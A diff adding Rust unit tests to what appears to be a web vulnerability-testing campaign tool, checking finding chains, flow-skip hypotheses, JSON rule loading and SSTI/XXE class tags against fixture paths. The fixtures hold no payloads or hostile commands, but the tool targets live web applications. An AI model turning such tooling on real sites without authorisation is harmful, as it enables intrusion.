+        let ch:Chain=serde_json::from_str(&raw).unwrap();
+        assert_eq!(ch.finding_ids.len(), 3, "chain must contain all three findings");
+        assert_eq!(ch.combined_severity, Severity::Critical, "Critical finding must propagate to chain severity");
+        let nchains:i64=c.db.query_row("SELECT count(*) FROM chains",[],|r|r.get(0)).unwrap();
+        assert_eq!(nchains, 1, "merge must leave exactly one chain");
+    }
+    #[test]
     fn chain_planner_gates_on_capability_and_materializes_chain() {
         let (_t,p)=new_campaign(); let c=Campaign::open(&p).unwrap();
         let eid=c.observe(EvidenceSource::Manual,"fixture route".into(),vec!["/search?q=x".into()],vec![]).unwrap();
@@ -2469,6 +2777,64 @@ mod tests {
         assert!(ch.finding_ids.contains(&current_fid),"current finding linked");
         let edges:i64=c.db.query_row("SELECT count(*) FROM chain_edges",[],|r|r.get(0)).unwrap();
         assert_eq!(edges,0,"planner itself must not create edges; escalation does");
+    }
+    #[test]
+    fn class_tag_recognizes_flow_skip() {
+        assert_eq!(class_tag(VerificationClass::FlowSkip), Some("flow_skip"));
+        assert_eq!(invariant_class("class:flow_skip"), Some("flow_skip"));
+        assert_eq!(invariant_class("chain:flow_skip"), Some("flow_skip"));
+    }
+    #[test]
+    fn flow_skip_requires_flow_rule_with_body() {
+        let t=tempdir().unwrap();
+        let p=init("https://example.test".into(),"flow test".into(),t.path().join("runs"),CampaignMode::Lab,true,5).unwrap();
+        let c=Campaign::open(&p).unwrap();
+        let eid=c.observe(EvidenceSource::Manual,"fixture".into(),vec!["/checkout/pay".into()],vec![]).unwrap();
+        let hid=c.hypothesize_core(
+            "Flow skip at /checkout/pay".into(), vec![eid], vec![], 75, "rejected".into(),
+            "attacker".into(), "/checkout/pay".into(), "POST".into(), "class:flow_skip".into(),
+            "flow enforced".into(), "2xx without prerequisite".into(), "4xx".into(),
+            "verify_class flow_skip".into(), "mutation".into(), vec![], Some("write_object".into()), None).unwrap();
+        c.verify_class(&hid, VerificationClass::FlowSkip).unwrap();
+        let h=c.list_hypotheses().unwrap().into_iter().find(|x|x.id==hid).unwrap();
+        assert_eq!(h.status, HypothesisStatus::Unresolved);
+        let note=h.result_note.as_deref().unwrap_or("");
+        assert!(note.contains("flow rule") || note.contains("flow-skip test"), "note should mention flow rule requirement; got {:?}", note);
+    }
+    #[test]
+    fn load_rules_persists_and_list_rules_orders() {
+        let (_t,p)=new_campaign(); let c=Campaign::open(&p).unwrap();
+        let rf=p.join("rules.json");
+        fs::write(&rf, r#"[{"kind":"once_only","path":"/redeem","body":"{\"c\":1}","concurrency":4},{"kind":"once_only","path":"/api/apply","body":"{\"x\":2}"}]"#).unwrap();
+        let n=c.load_rules(&rf).unwrap();
+        assert_eq!(n,2);
+        let rules=c.list_rules().unwrap();
+        assert_eq!(rules.len(),2);
+        assert_eq!(rules[0].path,"/api/apply"); // sorted
+        assert_eq!(rules[1].path,"/redeem");
+        let r=c.find_rule("once_only","/redeem").unwrap().expect("redeem rule");
+        assert_eq!(r.body.as_deref(), Some("{\"c\":1}"));
+        assert_eq!(r.concurrency, Some(4));
+        assert!(c.find_rule("once_only","/missing").unwrap().is_none());
+        assert!(c.find_rule("other_kind","/redeem").unwrap().is_none());
+    }
+    #[test]
+    fn load_rules_accepts_wrapper_object_and_rejects_bad_shape() {
+        let (_t,p)=new_campaign(); let c=Campaign::open(&p).unwrap();
+        let rf=p.join("wrapped.json");
+        fs::write(&rf, r#"{"rules":[{"kind":"once_only","path":"/x","body":"1"}]}"#).unwrap();
+        let n=c.load_rules(&rf).unwrap();
+        assert_eq!(n,1);
+        let bad=p.join("bad.json");
+        fs::write(&bad, r#"{"not_rules":[]}"#).unwrap();
+        assert!(c.load_rules(&bad).is_err());
+    }
+    #[test]
+    fn class_tag_recognizes_ssti_and_xxe() {
+        assert_eq!(class_tag(VerificationClass::Ssti), Some("ssti"));
+        assert_eq!(class_tag(VerificationClass::Xxe), Some("xxe"));
+        assert_eq!(invariant_class("class:ssti"), Some("ssti"));
+        assert_eq!(invariant_class("chain:xxe"), Some("xxe"));
     }
     #[test]
     fn race_requires_body_env_var_before_dispatching() {
